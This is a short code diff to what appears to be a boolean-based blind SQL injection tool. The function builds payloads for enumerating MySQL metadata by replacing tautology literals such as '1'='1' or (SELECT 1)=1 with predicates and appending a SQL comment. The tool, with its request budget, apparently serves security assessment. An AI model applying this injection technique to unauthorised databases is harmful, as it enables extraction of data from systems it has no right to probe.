@@ -1490,8 +1490,9 @@ def enumerate_mysql_metadata(
         if boolean_requests >= MAX_BOOLEAN_EXPLORER_REQUESTS:
             boolean_budget_exhausted = True
             return None
-        true_literal = next((literal for literal in ("'1'='1", '"1"="1', "1=1")
-                             if literal in boolean_true_suffix), None)
+        true_literal = next((literal for literal in (
+            "'1'='1", '"1"="1', "CAST(1 AS SIGNED)=1", "(SELECT 1)=1", "1=1",
+        ) if literal in boolean_true_suffix), None)
         if true_literal is None:
             raise ValueError("Verified Boolean assessment syntax cannot accept metadata predicates.")
         suffix = boolean_true_suffix.replace(true_literal, f"({predicate})", 1) + "-- "
